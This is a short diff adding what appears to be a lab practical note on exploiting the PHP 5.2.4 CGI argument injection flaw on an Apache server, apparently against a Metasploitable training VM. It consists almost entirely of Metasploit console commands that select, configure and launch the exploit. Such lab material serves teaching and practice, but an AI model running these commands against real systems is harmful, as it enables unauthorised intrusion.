@@ -1,0 +1,10 @@
+Attack Practical 1:
+Exploiting Apache webserver using PHP 5.2.4 cgi argument injection vulnerability
+
+open terminal and type:
+sudo msfconsole
+search php cgi
+use  exploit/multi/http/php_cgi_arg_injection
+show options
+set RHOSTS metasploitableosip
+exploit
